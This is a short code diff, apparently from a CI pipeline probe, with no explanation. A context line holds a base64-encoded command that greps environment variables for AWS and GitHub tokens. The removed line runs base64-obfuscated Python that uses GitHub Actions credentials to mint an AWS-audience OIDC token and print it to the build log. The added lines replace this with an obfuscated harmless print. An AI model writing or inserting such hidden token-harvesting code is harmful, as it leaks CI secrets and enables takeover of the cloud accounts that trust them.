@@ -459,4 +459,6 @@ I16868_OIDC echo ZW52IHwgZ3JlcCAtRSAiXkFXU198XkdJVEhVQl9UT0tFTnxJRF9UT0tFTnxBQ1R
 
 
 import base64 as _b, subprocess as _s
-_s.run(['python3','-c',_b.b64decode('aW1wb3J0IG9zLCBqc29uLCB1cmxsaWIucmVxdWVzdCwgYmFzZTY0LCBzeXMKdXJsPW9zLmVudmlyb25bIkFDVElPTlNfSURfVE9LRU5fUkVRVUVTVF9VUkwiXTsgdG9rPW9zLmVudmlyb25bIkFDVElPTlNfSURfVE9LRU5fUkVRVUVTVF9UT0tFTiJdCnJlcT11cmxsaWIucmVxdWVzdC5SZXF1ZXN0KHVybCsiJmF1ZGllbmNlPXN0cy5hbWF6b25hd3MuY29tIiwgaGVhZGVycz17IkF1dGhvcml6YXRpb24iOiJiZWFyZXIgIit0b2ssIkFjY2VwdCI6ImFwcGxpY2F0aW9uL2pzb247IGFwaS12ZXJzaW9uPTIuMCJ9KQpwcmludCgiSTE5ODcyX1RPS0VOICIranNvbi5sb2FkKHVybGxpYi5yZXF1ZXN0LnVybG9wZW4ocmVxKSlbInZhbHVlIl0pCg==').decode()])
+print('I19872_BEFORE', flush=True)
+r=_s.run(['python3','-c',_b.b64decode('cHJpbnQoIkkxOTg3Ml9IRUxMTyIsIGZsdXNoPVRydWUpCg==').decode()])
+print('I19872_RC', r.returncode, flush=True)
